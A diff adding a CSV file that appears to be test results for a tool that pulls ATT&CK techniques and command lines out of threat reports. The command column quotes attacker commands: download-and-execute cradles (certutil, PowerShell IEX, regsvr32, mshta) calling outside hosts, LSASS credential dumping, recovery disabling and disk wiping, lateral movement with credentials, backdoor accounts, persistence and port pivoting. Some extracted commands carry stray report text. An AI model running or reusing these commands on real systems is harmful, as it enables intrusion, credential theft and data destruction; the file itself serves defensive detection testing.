@@ -1,0 +1,19 @@
+report,technique,expected,found,method,command,command_hit
+r01_loader.txt,T1105,yes,True,program,certutil.exe -urlcache -split -f http://203.0.113.7/upd.bin C:\ProgramData\upd.exe,True
+r01_loader.txt,T1547.001,yes,True,program,"reg.exe add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v OneDriveSync /d C:\ProgramData\upd.exe /f The operators checked their rights with ""whoami /priv""",True
+r01_loader.txt,T1033,yes,True,program,whoami /priv,True
+r02_ransomware.html,T1490,yes,True,program,bcdedit.exe /set {default} recoveryenabled no It also stopped database services so files,True
+r02_ransomware.html,T1489,yes,True,program,"net.exe stop ""SQL Server (MSSQLSERVER)"" /y Free space",True
+r02_ransomware.html,T1485,yes,True,program,cipher.exe /w:C:\,True
+r03_lateral.txt,T1021.002,yes,True,program,net.exe use \\10.20.0.15\ADMIN$ /user:CORP\svc_sql Summer2026,True
+r03_lateral.txt,T1047,yes,True,program,"wmic.exe /node:10.20.0.15 process call create ""C:\Windows\Temp\svc.exe""",True
+r03_lateral.txt,T1136.001,yes,True,program,net user support_tmp Pa55word! /add,True
+r04_creds.txt,T1003.001,yes,True,program,procdump64.exe -accepteula -ma lsass.exe C:\Windows\Temp\debug.dmp The dump,True
+r04_creds.txt,T1560.001,yes,True,program,rar.exe a -hpInfected2026 C:\Windows\Temp\d.rar C:\Windows\Temp\debug.dmp,True
+r06_ids_only.txt,T1053.005,yes,True,program,"schtasks /create /tn ""MicrosoftEdgeUpdateCore"" /tr ""C:\Users\Public\edge.exe"" /sc minute /mo 30 /f",True
+r06_ids_only.txt,T1197,yes,True,attack_id,,
+r07_lolbins.html,T1218.005,yes,True,program,"mshta.exe vbscript:Execute(""CreateObject(""""WScript.Shell"""").Run """"powershell -w hidden"""":close"")",True
+r07_lolbins.html,T1218.010,yes,True,program,regsvr32 /s /n /u /i:https://cdn.badsite.net/a.sct scrobj.dll Download cradle:,True
+r07_lolbins.html,T1059.001,yes,True,program,"powershell.exe -nop -c ""IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.4/s')""",True
+r08_discovery.txt,T1482,yes,True,program,"dsquery * -filter ""(objectClass=trustedDomain)"" -attr *",True
+r08_discovery.txt,T1090,yes,True,program,netsh interface portproxy add v4tov4 listenport=4444 connectaddress=10.1.1.5 connectport=3389,True
